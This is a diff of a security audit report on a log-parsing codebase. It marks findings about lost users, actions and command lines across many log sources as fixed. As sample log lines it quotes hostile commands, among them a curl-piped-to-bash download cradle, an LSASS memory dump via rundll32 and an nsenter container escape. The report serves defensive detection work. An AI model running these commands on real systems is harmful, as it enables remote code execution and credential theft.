@@ -137,7 +137,7 @@ A/B isolatio`
 
 Both carry NO sourceIp, NO action, NO url, NO policy name — the whole message is the string "requests" (the last path segment of logName). The only difference between a sqlmap `
 
-### [netflow-ids] nfdump default text export never reaches parseNetFlow — dispatch gate requires the protocol token AFTER the arrow, but nfdump emits it BEFORE
+### [netflow-ids] ~~nfdump default text export never reaches parseNetFlow — dispatch gate requires the protocol token AFTER the arrow, but nfdump emits it BEFORE~~  **[FIXED]**
 
 - **Impact:** The dispatch gate at logParsers.ts:91352 is /^\d{4}-\d{2}-\d{2}\s+\d{2}:\d{2}:\d{2}.*\s+\S+\s*->\s*\S+.*\b(TCP|UDP|ICMP|GRE|ESP)\b/ — it demands a proto token to the RIGHT of the '->'. nfdump's default `-o line` output puts Proto to the LEFT (Date, Duration, Proto, Src:Port -> Dst:Port, Packets, Bytes, Flows), so branch 1 of parseNetFlow is dead code and the whole line falls through the entire text chain to the raw fallback. Every NetFlow v5/v9/IPFIX text export ingested this way is stored with category "raw", source "unknown", and NO destination IP, NO destination port, NO protocol, NO packets/bytes. sourceIp is only populated by the generic first-IP-in-line sweep, so there is not even a guaranteed direction. Any rule keying on destinationIp/port/protocol over flow data (egress to rare port, SMB lateral movement, C2 destination pivots) sees nothing.
 - **Should be claimed by:** parseNetFlow (logParsers.ts:3923), branch 1
@@ -153,7 +153,7 @@ Control, same data with proto moved after the`
 
 Same record with rule UserRule_AllowWebIn and tuple "1780437600,198.51.100.9,10.4.2.15,40000,443,T,I,A,B,,,," (an ALLOW) -> {`
 
-### [netflow-ids] parseNetflowB169Json claims any JSON with a nested "netflow" key but only reads FLAT top-level fields — Logstash/Elastic NetFlow codec output is stored as a completely empty network event
+### [netflow-ids] ~~parseNetflowB169Json claims any JSON with a nested "netflow" key but only reads FLAT top-level fields — Logstash/Elastic NetFlow codec output is stored as a completely empty network event~~  **[FIXED]**
 
 - **Impact:** parseNetflowB169Json (logParsers.ts:24234) gates on `if (!obj.netflow && obj.source !== 'netflow' && !obj.flow_records) return null;` (logParsers.ts:24237) — the presence of the nested `netflow` object is enough to claim. Its emission block then reads only flat top-level keys (obj.src_ip || obj.source_ip, obj.dst_ip || obj.dest_ip) and never touches netflow.ipv4_src_addr / ipv4_dst_addr / l4_dst_port / protocol, and emits no port or protocol field at all. Nested `netflow.*` is precisely the shape the Logstash netflow codec and the Elastic Filebeat netflow module produce, i.e. one of the most common NetFlow v5/v9 JSON delivery paths. Every such flow lands as an empty-message, IP-less, port-less, protocol-less row. It is strictly worse than not claiming: parseNetflowJson (logParsers.ts:53313) already declined at logParsers.ts:54813 because there is no top-level src_addr, and the generic JSON fallback would at least have put the whole flow payload into `message` where a regex rule could hit it — parseNetflowB169Json truncates it to "". Beaconing, egress-volume, and lateral-SMB rules are blind on this source.
 - **Should be claimed by:** a parser that reads the nested netflow.* fields; parseNetflowJson (logParsers.ts:53313) is the closest existing one but only understands flat src_addr/dst_addr
@@ -161,7 +161,7 @@ Same record with rule UserRule_AllowWebIn and tuple "1780437600,198.51.100.9,10.
 
 v5 record ({"netflow":{"version":5,...,"ipv4_src_addr":"203.0.113.77","ipv4_dst_addr":"10.4.2.15","l4_src_port":54321,"l4_dst_port":3389,"in_pkts":9000,"in_bytes":540000,"pr`
 
-### [netflow-ids] Corelight/Zeek notice.log: the notice name (`note`) and description (`msg`) never reach the message, and `actions[0]` shadows `note` in `action` — every notice normalizes to the same string
+### [netflow-ids] ~~Corelight/Zeek notice.log: the notice name (`note`) and description (`msg`) never reach the message, and `actions[0]` shadows `note` in `action` — every notice normalizes to the same string~~  **[FIXED]**
 
 - **Impact:** parseCorelight's message template (logParsers.ts:52614) interpolates only _path, src, dst, proto and service — it never references obj.note or obj.msg. The action fallback chain at logParsers.ts:52618-52621 is `conn_state || actions[0] || note`, and Zeek populates actions[] with the constant Notice::ACTION_LOG on essentially every notice, so `note` is unreachable in practice (proven by the control run where deleting `actions` makes note appear). notice.log IS the alert-bearing Zeek/Corelight log type: Intel::Notice, Scan::Port_Scan, SSL::Invalid_Server_Cert, TeamCymruMalwareHashRegistry::Match, Traceroute::Detected. Every one of them now produces the same message text and the same action value, so no detection rule, dedup key, or triage query can tell them apart, and `msg` — which carries the actual intel indicator that hit — is discarded entirely.
 - **Should be claimed by:** parseCorelight, but its message/action must include `note` and `msg` for _path === "notice"
@@ -169,7 +169,7 @@ v5 record ({"netflow":{"version":5,...,"ipv4_src_addr":"203.0.113.77","ipv4_dst_
 
 Same record with note "SSL::Invalid_Server_Cert" and msg "SSL certificate validation failed with (self signed certif`
 
-### [netflow-ids] Darktrace model breach name is read from the wrong path (`threat.name`) — the real API puts it at `model.then.name`, so every model breach reads "anomaly"
+### [netflow-ids] ~~Darktrace model breach name is read from the wrong path (`threat.name`) — the real API puts it at `model.then.name`, so every model breach reads "anomaly"~~  **[FIXED]**
 
 - **Impact:** logParsers.ts:52023 reads `obj.threat?.name || obj.model_name || "anomaly"`. Darktrace's /modelbreaches API carries the model under `model.then` / `model.now`, not `threat` and not `model_name`, so the fallback literal "anomaly" is emitted for every breach. The Darktrace model name IS the detection identity — it is what the analyst triages on and what any correlation/suppression rule keys on. Collapsing "Compromise / Beaconing to Rare Endpoint" and "Device / Anomalous SMB Session" (and every other model) into one indistinguishable string means Darktrace contributes a score and a device and nothing else. The breach's destination is also never emitted (destinationIp absent).
 - **Should be claimed by:** parseDarktrace, reading model.then.name / model.now.name
@@ -179,7 +179,7 @@ Same shape with model.then.name = "Device / Anomalous SMB Session" -> {"message"
 
 Control with the synthetic shape the parser`
 
-### [vpn-network] OpenVPN credential-failure lines fall through to the raw fallback — no vpn category, no action, no user
+### [vpn-network] ~~OpenVPN credential-failure lines fall through to the raw fallback — no vpn category, no action, no user~~  **[FIXED]**
 
 - **Impact:** This is OpenVPN's canonical native log format (`--log` file / stdout: 'Day Mon DD HH:MM:SS YYYY <peer> <message>'), and 'TLS Auth Error: Auth Username/Password verification failed for peer' is THE line a wrong-password/brute-force attempt emits. Both gates miss it: the dispatch gate (server/logParsers.ts:91397-91404) accepts only openvpn/ovpn-, 'TLS: Initial packet from', 'MULTI:', 'VERIFY OK|ERROR ... CN=', 'AUTH_FAILED'; parseOpenVPN's own gate (4366-4372) is the same set. Yet parseOpenVPN's isFailed regex at line 4373 explicitly contains `TLS (?:Auth )?Error` — dead code it can never see. Result: OpenVPN password-spray/brute-force lands in category="raw" with action=undefined, so any rule keyed on category=vpn or action=auth_failed counts zero, and per-source failure thresholds never fire.
 - **Should be claimed by:** openvpn (parseOpenVPN, server/logParsers.ts:4361)
@@ -187,7 +187,7 @@ Control with the synthetic shape the parser`
 OVPN-untagged-authfail2    {"p":"raw","cat":"raw","lvl":"error","src":"198.51.100.77","msg":"Tue May 14 09:10:42 2024 198.51.100.77:51235 TLS Error: TLS handshake failed"}
 Positive control, same event with the syslog program`
 
-### [vpn-network] Pulse Connect Secure / Ivanti: username dropped on every native-format line, including auth failures
+### [vpn-network] ~~Pulse Connect Secure / Ivanti: username dropped on every native-format line, including auth failures~~  **[FIXED]**
 
 - **Impact:** parsePulseSecure (server/logParsers.ts:4993) reads the user only from key=value pairs — `user: safeUser(kv.primaryUsername || kv.user)` at line 5008 — but the native Ivanti Connect Secure / Pulse `ive` syslog format contains no `=` at all, so kv is empty and user is always undefined. Every Ivanti VPN auth failure, session start and session end arrives with no user attribution. Password spray, impossible-travel, and per-user VPN-anomaly detection on the single most-exploited VPN appliance family are all blind. Everything else on the line (IP, action, category) is extracted correctly, so the event looks healthy in the UI while the actor is missing.
 - **Observed:** `PCS-auth-failed            {"p":"pulse-secure","cat":"vpn","lvl":"warn","src":"198.51.100.77","act":"block","msg":"..."}   <- no `user` key at all
@@ -196,14 +196,14 @@ PCS-pri-auth-failed (with <134> PRI header) — same, no `user`
 Positive control with the KV form:
 PCS-kv-control             {"`
 
-### [vpn-network] Cisco NX-OS config-change event loses the actor (who changed the switch config)
+### [vpn-network] ~~Cisco NX-OS config-change event loses the actor (who changed the switch config)~~  **[FIXED]**
 
 - **Impact:** The only actor-extraction pattern for config changes is `\bby\s+([\w.@\\-]+)\s+on\s+(?:console|vty|tty)` (server/logParsers.ts:1816), which requires the literal token console/vty/tty immediately after 'on'. IOS writes 'on vty0' and matches; NX-OS writes 'on <ip>@pts/N' and does not. Unauthorized-config-change detection on the entire Nexus datacenter switching fleet records the change with no username, so 'config changed by a non-approved admin' and per-admin change-rate rules cannot fire. Same regex shape means IOS-XR/other 'by <user> on <tty-path>' variants are affected too.
 - **Observed:** `NXOS-vshd-control          {"p":"cisco","cat":"network","lvl":"warn","src":"10.1.1.50","msg":"Configured from vty by admin on 10.1.1.50@pts/0"}   <- no `user`
 Positive control, the IOS wording:
 IOS-config-control         {"p":"cisco","cat":"network","lvl":"warn","src":"10.1.1.50","user":"netadmin","msg":"Configured from console by netadmin on vty0 (10.1.1.50)"}`
 
-### [vpn-network] Network-gear AAA authentication failures lose the attempted username (pam_aaa / PAM shapes)
+### [vpn-network] ~~Network-gear AAA authentication failures lose the attempted username (pam_aaa / PAM shapes)~~  **[FIXED]**
 
 - **Impact:** parseCiscoSyslog has no `for user <x>` pattern (server/logParsers.ts:1813-1816), and parseCiscoNXOS (5742) — which is unreachable behind it anyway (dispatch offset 264 vs 839) — never extracts a user either. So management-plane brute force against switches and routers is recorded with an IP but no target account: you cannot distinguish credential stuffing against `admin` from a single user fat-fingering a password, and 'attempts against a privileged account' rules never match. The second line additionally misses category=authentication because facility DAEMON / mnemonic SYSTEM_MSG do not hit the auth heuristic at line 1801, so it will not even appear in an authentication-scoped search.
 - **Observed:** `NXOS-authpriv-control      {"p":"cisco","cat":"authentication","lvl":"error","src":"203.0.113.9","act":"fail","msg":"pam_aaa:Authentication failed for user admin from 203.0.113.9 - dcos_sshd[12345]"}   <- no `user`
@@ -217,21 +217,21 @@ NXOS-aaa-login-fail2       {"p":"cisco","cat":"network","lvl":"error","src":"198
 FAILURE (LOGIN_STATUS=LOGIN_ERROR_INVALID_PASSWORD) -> {"parser":"salesforce","lvl":"warn","msg":"Login user=jdoe@contoso.com status=LOGIN_ERROR_INVALID_PASSWORD","action":"block"}
 Every normalized field (level, action, source, category) is byte-identical between the two.`
 
-### [saas-collab] GitLab audit_json.log: the change/from/to triple is dropped — repo made public and Developer->Owner escalation both collapse to a generic "<Type> change"
+### [saas-collab] ~~GitLab audit_json.log: the change/from/to triple is dropped — repo made public and Developer->Owner escalation both collapse to a generic "<Type> change"~~  **[FIXED]**
 
 - **Impact:** Two of the highest-value GitLab detections become impossible. "Repository visibility changed to Public" and "member promoted to Owner/Maintainer" both normalize to the same two constant strings (`Project change` / `User change`), so a rule cannot distinguish a privilege escalation from an archive, a rename, or a description edit. It also emits a bare numeric where a name belongs (`Project=77` is actually user bob), which breaks entity pivoting and enrichment.
 - **Should be claimed by:** parseGitLabAudit — needs to read change/from/to/target_details/entity_path
 - **Observed:** `access_level Developer->Owner -> {"parser":"gitlab","lvl":"info","msg":"User change Project=77 by Mallory Admin","action":"User change"}
 visibility Private->Public -> {"parser":"gitlab","lvl":"info","msg":"Project change Project=42 by Mallory Admin","action":"Project change"}`
 
-### [saas-collab] GitLab audit_events REST API records fail every parser and fall through to raw generic JSON — actor, action and target all lost
+### [saas-collab] ~~GitLab audit_events REST API records fail every parser and fall through to raw generic JSON — actor, action and target all lost~~  **[FIXED]**
 
 - **Impact:** Any deployment pulling GitLab audit events via the REST API (the standard route for gitlab.com SaaS, where audit_json.log is not available) gets zero normalized fields: no user, no action, no repo, no level. Every GitLab audit rule silently matches nothing, and the events look like inert generic JSON in search. Only sourceIp survives, via generic IP scraping.
 - **Should be claimed by:** parseGitLabAudit (logParsers.ts:52060) — gate must also accept obj.details.author_name
 - **Observed:** `{"parser":"json","src":"json","lvl":"info","cat":"application","msg":"{\"id\":21,\"author_id\":3,...}","user":undefined,"ip":"203.0.113.5","action":undefined}
 (message is the entire raw JSON blob; user and action are unset)`
 
-### [saas-collab] Box: file name is read from source.name but Box puts it in source.item_name — every file event loses its target object, and an open public link is level=info/action=allow
+### [saas-collab] ~~Box: file name is read from source.name but Box puts it in source.item_name — every file event loses its target object, and an open public link is level=info/action=allow~~  **[FIXED]**
 
 - **Impact:** On the file-sharing service where the file IS the finding, every SHARE / DOWNLOAD / UPLOAD / DELETE arrives with no target object — you can see that jane@contoso.com shared something, never what. And because action is overwritten with allow/deny instead of the event type (unlike the Slack and Dropbox parsers, which preserve it), a rule cannot key on the share action either: an open public link to Q3-Forecast-FINAL.xlsx is field-for-field identical to a routine preview.
 - **Should be claimed by:** parseBoxEvents — source.item_name and additional_details.shared_link.access must be read
@@ -239,7 +239,7 @@ visibility Private->Public -> {"parser":"gitlab","lvl":"info","msg":"Project cha
 DOWNLOAD -> {"parser":"box","lvl":"info","msg":"DOWNLOAD:  user=jane@contoso.com","action":"allow"}
 FAILED_LOGIN (source is a USER object, which does have .name) -> {"parser":"box","lvl":"warn","msg":"FAILED_LOGIN: Unknown User user=mallory@evil.test","a`
 
-### [linux-unix] Syslog-forwarded sudo loses the invoking user AND the privileged command — inner re-parse override discards the auth normalization
+### [linux-unix] ~~Syslog-forwarded sudo loses the invoking user AND the privileged command — inner re-parse override discards the auth normalization~~  **[FIXED]**
 
 - **Impact:** parseSyslog3164 DOES produce the correct auth record (AUTH_PROGRAM_RE matches 'sudo', parseAuthLog is called, syslog3164_auth is returned). The dispatch site then throws it away: server/logParsers.ts:91027-91033 re-parses the inner message and prefers ANY result whose parserUsed is not "raw" or "syslog3164". A sudo body is nothing but k=v pairs, so kv-generic always wins. The exclusion list never included "kv-generic" (nor did it consider that the outer result was already a specialised auth parse). Result: for any host forwarding auth.log over syslog — the normal enterprise deployment — sudo privilege escalation arrives as category "general" with user NULL and action NULL. Rules like `action~"sudo:"`, `category=authentication user=<x>`, and every sudo/privilege-escalation dashboard silently see zero events from forwarded hosts while working fine on locally-read files. sshd survives (its message has no k=v, see E-3164-pri-sshd-failed → syslog3164_auth) which makes the gap invisible in spot checks.
 - **Should be claimed by:** syslog3164_auth (parseSyslog3164 → parseAuthLog, server/logParsers.ts:1016)
@@ -250,7 +250,7 @@ The IDENTICAL event without the <PRI> prefix parses correctly:
 
 And the inner pa`
 
-### [linux-unix] RFC5424-forwarded Linux auth is never normalized — a failed root SSH login is field-identical to a successful publickey login
+### [linux-unix] ~~RFC5424-forwarded Linux auth is never normalized — a failed root SSH login is field-identical to a successful publickey login~~  **[FIXED]**
 
 - **Impact:** parseSyslog3164 (server/logParsers.ts:1016) has the AUTH_PROGRAM_RE → parseAuthLog hand-off; parseSyslog5424 (server/logParsers.ts:922-963) has no equivalent, and the dispatcher's inner re-parse cannot rescue it because the bare message 'Failed password for root from ...' has no syslog framing for parseAuthLog's regex to anchor on (it returns "raw", which the branch rejects). RFC5424 is what rsyslog emits with RSYSLOG_SyslogProtocol23Format and what syslog-ng's syslog() driver emits — the standard for TLS/relay forwarding. Every SSH brute-force, every successful root login, every sudo from such a host lands as category "syslog", level "info", user NULL, action NULL. Brute-force threshold rules (count of action=login_failed per user/IP), impossible-travel, and first-time-root-login detections all see nothing. This is the same shape as the confirmed parseAzureLog defect: failure and success become indistinguishable.
 - **Should be claimed by:** parseAuthLog via an AUTH_PROGRAM_RE hand-off mirroring parseSyslog3164:1016
@@ -260,7 +260,7 @@ And the inner pa`
 
 user, action and port are ALL abse`
 
-### [linux-unix] auditd EXECVE argv is never reconstructed, and the post-parse extractor files the attacker's command line into fields.userAgent
+### [linux-unix] ~~auditd EXECVE argv is never reconstructed, and the post-parse extractor files the attacker's command line into fields.userAgent~~  **[FIXED]**
 
 - **Impact:** parseAuditd (server/logParsers.ts:1151-1195) parses a0/a1/a2 into its `fields` map but emits none of them; EXECVE is the record that carries the argv, so the executed command line — the single highest-value field in Linux process telemetry — is dropped from every structured field. Worse, _extractDetectionFields' user-agent fallback (server/logParsers.ts:558-561) matches any trailing quoted token containing curl/wget/python/Mozilla, so a curl-piped-to-shell download-cradle lands in fields.userAgent. That is doubly harmful: command-line rules (`fields.commandLine contains "| bash"`, LOLBin/download-cradle detections) find nothing, and user-agent rules/UEBA UA baselines are polluted with shell commands. Detection rules cannot recover this from `message` either, since matching a shell command as a UA is what caused the misfiling in the first place.
 - **Observed:** `### execve-argv :: {"p":"auditd","cat":"process","lvl":"info","fields":{"userAgent":"curl -s http://198.51.100.9/x.sh | bash"}}
@@ -270,25 +270,25 @@ No user, no action, no fields.commandLine, no fields.processName. A second EXECV
 
 ## MEDIUM (23)
 
-### [edr] fields.commandLine is never populated for the prefixed key names MDE / Carbon Black / Cortex XDR actually emit — _kvMatch's `(?:\b|")` prefix can't match inside ProcessCommandLine / process_cmdline / actor_process_command_line
+### [edr] ~~fields.commandLine is never populated for the prefixed key names MDE / Carbon Black / Cortex XDR actually emit — _kvMatch's `(?:\b|")` prefix can't match inside ProcessCommandLine / process_cmdline / actor_process_command_line~~  **[FIXED]**
 
 - **Impact:** The command line is the single highest-value EDR field and it is NULL in storage for the three biggest EDR sources. server/logNormalizer.ts:528 maps fields.commandLine → the `CommandLine` alias that populates normalized_payload, so encoded-PowerShell / LOLBin / living-off-the-land rules keying on CommandLine match nothing on MDE DeviceProcessEvents, Carbon Black Cloud alerts, or Cortex XDR alerts. The MDE message compounds it: `"ProcessCreated WINWORD.EXE"` names the *initiating* parent, so powershell.exe and its -EncodedCommand payload appear in no field an analyst or rule reads.
 - **Should be claimed by:** _kvMatch key list must include ProcessCommandLine / InitiatingProcessCommandLine / process_cmdline / parent_cmdline / actor_process_command_line, or the vendor parsers must pre-populate fields.commandLine
 - **Observed:** `A1_mde_ProcessCommandLine → {"parserUsed":"defender","level":"info","message":"ProcessCreated WINWORD.EXE","hostname":"fin-ws-014.corp.local","user":"jsmith","action":"ProcessCreated","fields":{"fileName":"powershell.exe"}} — no commandLine, no processName, no parentProcess. Same for Carbon Black: B1_cb_process_cmdline (real key `process_cmdline`) → fields:{"processName":"powershell.exe"} only. An`
 
-### [edr] Microsoft Defender for Endpoint /api/alerts payload loses the device — parseMSDefenderXDRJson claims it on the da637… id but only reads deviceName, not computerDnsName
+### [edr] ~~Microsoft Defender for Endpoint /api/alerts payload loses the device — parseMSDefenderXDRJson claims it on the da637… id but only reads deviceName, not computerDnsName~~  **[FIXED]**
 
 - **Impact:** A High-severity credential-dumping (T1003.001) alert lands with no device attribution: no host to isolate, no join to the machine's other telemetry, no per-asset risk contribution. The evidence[].sha256 is also not surfaced into iocs (the post-parse IOC sweep only scans `message`, and the hash is not in the message), so threat-intel enrichment and hash pivots miss it, and `status: New` never reaches `action`.
 - **Should be claimed by:** parseMSDefenderEndpoint (server/logParsers.ts:49468) or parseMSDefenderEndpointRich (45200)
 - **Observed:** `E1_mde_computerDnsName_REAL → {"parserUsed":"parseMSDefenderXDRJson","source":"mdefender-xdr","level":"error","message":"Defender XDR: Suspicious credential dumping activity severity=High category=CredentialAccess MITRE=T1003.001","user":"jsmith","fields":{"fileName":"rundll32.exe","mitreTechniqueId":"T1003.001"}} — no hostname, no sourceIp, no iocs, no action.`
 
-### [edr] CrowdStrike Falcon Streaming DetectionSummaryEvent: the prevention verdict (PatternDispositionDescription) and Tactic/Technique never reach the event — parseEDRJson claims it ahead of parseCrowdStrikeFalconJson
+### [edr] ~~CrowdStrike Falcon Streaming DetectionSummaryEvent: the prevention verdict (PatternDispositionDescription) and Tactic/Technique never reach the event — parseEDRJson claims it ahead of parseCrowdStrikeFalconJson~~  **[FIXED]**
 
 - **Impact:** Every CrowdStrike detection arrives with action undefined, so nothing distinguishes "Prevention, process killed." from a detect-only alert on an unmitigated host. Triage rules and SOAR playbooks that branch on action (blocked vs not) cannot fire, and the MITRE Tactic/Technique CrowdStrike already assigned is discarded rather than mapped into fields.mitreTechniqueId (the extractor only finds a literal T#### string, which the Streaming payload does not contain).
 - **Should be claimed by:** parseCrowdStrikeFalconJson (server/logParsers.ts:48553)
 - **Observed:** `cs_streaming_detect → {"parserUsed":"crowdstrike","source":"crowdstrike","level":"error","message":"Credential Theft via LSASS Memory Dump","hostname":"FIN-WS-014","user":"CORP\\jsmith","sourceIp":"10.20.30.40","iocs":["sha256:…","md5:…"],"fields":{"commandLine":"rundll32.exe …comsvcs.dll, MiniDump 624 …","fileName":"rundll32.exe","filePath":"…"}} — the result has NO `action` key and no Tactic/Tec`
 
-### [privileged-access] parseBeyondTrustJson: status "Denied" does not match /deny/, so a blocked privileged execution is level info with no action field
+### [privileged-access] ~~parseBeyondTrustJson: status "Denied" does not match /deny/, so a blocked privileged execution is level info with no action field~~  **[FIXED]**
 
 - **Impact:** A policy-blocked privileged launch (here mimikatz.exe blocked by an EPM policy) is indexed at level info with action undefined, so it sits below any severity threshold and matches no rule filtering on action=deny/block. Denied elevations are precisely the events an EPM integration is deployed to surface. Also note `user: String(obj.user ?? obj.User ?? obj.username ?? "unknown")` — a record with no user field gets the literal string "unknown" as its principal (not undefined, and not passed through safeUser), which collapses all such events onto one synthetic entity in UEBA. (Confidence note: the {policy_name, status, user, application, source_ip, session_id} key set is the shape documented in this file's own comment above parseBeyondTrustJson, not a shape I verified against BeyondTrust output; the /deny/ vs "Denied" mismatch itself is a code-level fact independent of the input.)
 - **Should be claimed by:** parseBeyondTrustJson (same parser — level/action logic is wrong, not the dispatch)
@@ -329,18 +329,18 @@ param.user="backupsvc" -> {"parserUsed":"mongodb","source":"mongodb","level":"wa
 - **Should be claimed by:** parseProofpointTAPJson (server/logParsers.ts:47157) — its recursive call needs to bypass the top-level threatType/classification gate
 - **Observed:** `parseLogLine → {"p":"json","lvl":"info","cat":"application","ts":"2026-07-30T22:00:00.000Z","msg":"{\"queryEndTime\":\"2026-07-30T22:00:00Z\",\"messagesBlocked\":[{\"GUID\":..."} — no user, no action, no sourceIp, category "application".`
 
-### [container-k8s] Falco k8s_audit-plugin alerts lose the actor entirely: ka.user.name / ka.target.namespace are never read, and parseSysdigSecure (which does read them) is unreachable
+### [container-k8s] ~~Falco k8s_audit-plugin alerts lose the actor entirely: ka.user.name / ka.target.namespace are never read, and parseSysdigSecure (which does read them) is unreachable~~  **[FIXED]**
 
 - **Impact:** Falco's k8saudit ruleset (Create Privileged Pod, Attach/Exec Pod, Create HostNetwork Pod, K8s Secret Get Successfully, ClusterRole With Wildcard Created) is the primary k8s runtime detection source. Every one of those alerts is stored with no actor and no namespace — you get 'a privileged pod was created somewhere by someone'. The alert cannot be pivoted to an identity, joined to the audit trail, or scoped to a namespace.
 - **Should be claimed by:** parseSysdigSecure (defined 50629, dispatched 57748) — reads ka.user.name / ka.source_ip
 - **Observed:** `parseLogLine -> {"source":"falco","level":"error","category":"container_security","message":"[Create Privileged Pod] 14:14:00.000000000: Critical Pod started with privileged container","parserUsed":"falco","fields":{"mitreTechniqueId":"T1610"}} — no `user`, no `hostname`, no namespace, no pod name. output_fields was deliberately placed FIRST so the whole block sits inside the 500-char rawLine wind`
 
-### [container-k8s] Falco: `hostname` is set to the container name (node identity discarded), and container.id / k8s.ns.name / k8s.pod.name / proc.cmdline are never surfaced
+### [container-k8s] ~~Falco: `hostname` is set to the container name (node identity discarded), and container.id / k8s.ns.name / k8s.pod.name / proc.cmdline are never surfaced~~  **[FIXED]**
 
 - **Impact:** Asset correlation and UEBA bind Falco alerts to a host named after a container, so per-node baselining and host-based joins are wrong. Container id, pod and namespace — the three identifiers needed to answer 'which workload' and to contain it — are absent from every Falco alert, and the command line (the field a shell/escape rule keys on) is only present by accident of JSON key ordering.
 - **Observed:** `parseLogLine -> {"source":"falco","level":"error","message":"[Namespace escape nsenter] 14:30:00.000000000: Critical Namespace escape via nsenter","user":"root","hostname":"payments","parserUsed":"falco","fields":{"commandLine":"nsenter -t 1 -m -u -i -n /bin/bash","mitreTechniqueId":"T1611"}}. `hostname` is "payments" (output_fields["container.name"]) while the real node `ip-10-42-7-19.ec2.interna`
 
-### [container-k8s] Falco: the remote endpoint of an outbound connection (fd.sip / fd.rip) is never mapped to destinationIp
+### [container-k8s] ~~Falco: the remote endpoint of an outbound connection (fd.sip / fd.rip) is never mapped to destinationIp~~  **[FIXED]**
 
 - **Impact:** Falco's C2 / unexpected-outbound-connection rules are the container network-detection workhorse, and threat-intel enrichment plus egress-blocklist correlation key on destinationIp. With destinationIp never populated, no IOC match, no egress rule and no destination-based hunting query can fire on a Falco alert.
 - **Observed:** `parseLogLine -> {"source":"falco","level":"warn","message":"[Unexpected outbound connection destination] 14:12:09.410221000: Warning Unexpected outbound connection destination (connection=10.42.9.5:44122->45.77.12.9:443 lport=44122 rport=443 fd_type=ipv4 fd_proto=tcp evt_type=connect user=root process=curl container_id=c1d2e3f40506 container_name=api k8","sourceIp":"10.42.9.5","user":"root","hostn`
@@ -391,14 +391,14 @@ The C2 domain "c2.evil-domain.ru" is absent from message, iocs, and every field.
 
 Control with a synthetic top-level dst_ip -> {"message":"[T:95/C:90] Hidden HTTPS Tunnel src=10.4.2.15 dst=203.0`
 
-### [vpn-network] Cisco ASA: username dropped on the 'User authentication failed' (611102) and VPN session-disconnect (113019) messages
+### [vpn-network] ~~Cisco ASA: username dropped on the 'User authentication failed' (611102) and VPN session-disconnect (113019) messages~~  **[FIXED]**
 
 - **Impact:** parseCiscoSyslog's user chain (server/logParsers.ts:1813-1816) covers `User <x>`, `[user: x]`, `user = x`, and `by x on console|vty|tty`. It does not cover ASA's `Uname: x` (611101/611102) or `Username = x` (113019/113005 variants) — note `\buser\s*=\s*` cannot match inside the word 'Username'. 611102 is ASA's generic 'User authentication failed' message (device and WebVPN auth), so failed-login-by-user counting on ASA is silently lossy; 113019 is the VPN session-teardown record carrying Duration/Bytes xmt/Bytes rcv, so VPN data-exfil-volume rules lose the user they must pivot on.
 - **Observed:** `ASA-611102-auth-failed     {"p":"cisco","cat":"network","lvl":"info","src":"198.51.100.77","act":"fail","msg":"User authentication failed: Ip address: 198.51.100.77, Uname: jsmith"}   <- no `user`
 ASA-611101-auth-ok         {"p":"cisco",...,"src":"203.0.113.45","msg":"User authentication succeeded: Ip address: 203.0.113.45, Uname: jsmith"}   <- no `user`
 ASA-113019-disconnect      {"p":"cisco","ca`
 
-### [vpn-network] Fortinet SSL-VPN and IPsec events are categorized "system", not vpn/authentication
+### [vpn-network] ~~Fortinet SSL-VPN and IPsec events are categorized "system", not vpn/authentication~~  **[FIXED]**
 
 - **Impact:** FORTINET_CATEGORIES (server/logParsers.ts:1866-1879) has no "vpn" key, so `FORTINET_CATEGORIES[subtype] || FORTINET_CATEGORIES[type]` (line 1915) falls back to type="event" -> "system". FortiGate is one of the highest-volume SSL-VPN fleets, and every one of its tunnel-up / tunnel-down / ssl-login-fail records is filed as routine system noise. Any correlation rule, dashboard, or UEBA feature scoped to category in (vpn, authentication) silently excludes the entire Fortinet SSL-VPN estate — including a brute force against `administrator` at level=alert, which shows up under "system".
 - **Observed:** `FGT-subtype-sslvpn-user    {"p":"fortinet-fortigate","cat":"system","lvl":"error","src":"198.51.100.77","user":"administrator","act":"ssl-login-fail",...}
@@ -406,14 +406,14 @@ FGT-sslvpn-tunnel-up       {"p":"fortinet-fortigate","cat":"system",...,"act":"t
 FGT-sslvpn-tunnel-down     {"p":"fortinet-fortigate","cat":"system",...,"act":"tunnel-down"}
 FGT-ipsec-xauth            {"p":"fortinet-fortigate","cat":"s`
 
-### [saas-collab] SharePoint/OneDrive external-share audit is claimed by parseOffice365; parseSharePointAudit is structurally unreachable and the shared file + external recipient are dropped
+### [saas-collab] ~~SharePoint/OneDrive external-share audit is claimed by parseOffice365; parseSharePointAudit is structurally unreachable and the shared file + external recipient are dropped~~  **[FIXED]**
 
 - **Impact:** The exfiltration signal is gutted. The anonymous/public link event keeps only the actor and the operation name — the FILE that was exposed (ObjectId / SourceFileName), the SITE, and the external recipient (TargetUserOrGroupName=mallory@evil.test) are all discarded, and the event is emitted at level info in category=authentication so it does not surface as a data-access alert. A rule keying on "anonymous link to a file in /sites/Finance" or on the guest recipient cannot fire; analysts cannot tell which document left the tenant.
 - **Should be claimed by:** parseSharePointAudit (logParsers.ts:48083, dispatched at 56137)
 - **Observed:** `{"parser":"office365","src":"o365-sharepoint","lvl":"info","cat":"authentication","msg":"AnonymousLinkCreated by jdoe@contoso.com","user":"jdoe@contoso.com","ip":"203.0.113.44","action":"AnonymousLinkCreated"}
 Same for OneDrive: {"parser":"office365","src":"o365-onedrive","lvl":"info","cat":"cloud","msg":"FileDownloaded by jdoe@contoso.com"} — ObjectId customer-list.csv absent.`
 
-### [linux-unix] parseAuditd steals every SELinux AVC line from parseSELinuxAVC — denial verdict, comm and security contexts all dropped
+### [linux-unix] ~~parseAuditd steals every SELinux AVC line from parseSELinuxAVC — denial verdict, comm and security contexts all dropped~~  **[FIXED]**
 
 - **Impact:** Dispatch is source-ordered: parseAuditd is dispatch step 10 (gate `/^type=\w+\s+msg=audit/` at server/logParsers.ts:91145) and parseSELinuxAVC is step 230 (server/logParsers.ts:92704). Native /var/log/audit/audit.log lines start with `type=AVC msg=audit(`, so parseAuditd claims 100% of them and parseSELinuxAVC is structurally unreachable for the primary AVC source. parseAuditd emits action=undefined (no op= in an AVC record, and isExec is false so the exe fallback doesn't fire either), so `action=deny` / `action=block` rules never match an SELinux denial. Note also that a granted AVC is stamped level "warn" identically to a denial. The confining process (comm="nginx") and the target type (tcontext=...shadow_t) — the two fields any SELinux-denial rule keys on — are dropped. The `node=`-prefixed variant behaving differently proves the same event is normalized two incompatible ways depending only on transport.
 - **Should be claimed by:** selinux-avc (parseSELinuxAVC, server/logParsers.ts:41946 — dispatch step 230, line 92704)
